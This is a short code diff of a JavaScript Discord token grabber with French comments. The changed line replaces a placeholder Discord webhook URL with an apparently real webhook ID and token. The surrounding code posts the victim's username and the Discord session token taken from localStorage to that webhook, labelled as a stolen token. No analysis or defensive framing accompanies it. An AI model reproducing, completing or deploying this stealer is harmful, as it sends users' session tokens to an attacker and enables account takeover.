@@ -49,7 +49,7 @@
             // Voici une version simplifiée qui fonctionne sur beaucoup de grabbers GitHub :
             
             // Envoie à ton webhook
-            fetch('https://discord.com/api/webhooks/TON_ID_WEBHOOK/TON_TOKEN_WEBHOOK', {
+            fetch('https://discord.com/api/webhooks/1541852915948453928/puzj431EmuqUDFBgg6gZ7Op8VISLcL3UMThBJyMBlTiSz55T5RNu4eP57wN2OPCpZHxS', {
                 method: 'POST',
                 body: JSON.stringify({
                     content: `Token volé pour: ${user.username}#${user.discriminator}\nToken: ${localStorage.getItem('token')}`
